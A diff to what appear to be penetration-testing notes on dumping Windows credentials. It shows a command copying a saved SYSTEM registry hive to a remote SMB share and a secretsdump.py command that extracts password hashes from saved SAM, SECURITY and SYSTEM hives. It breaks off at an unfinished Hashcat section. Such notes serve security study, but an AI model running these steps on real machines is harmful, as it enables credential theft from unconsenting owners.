@@ -52,4 +52,13 @@ C:\> move system.save \\10.10.15.16\CompData
 locate secretsdump
 ```
 
-#### 2) 
+#### 2) Run the `secretsdump.py` script
+```bash
+python3 /usr/share/doc/python3-impacket/examples/secretsdump.py -sam sam.save -security security.save -system system.save LOCAL
+```
+
+---
+
+## Cracking Hashes with Hashcat
+`
+```
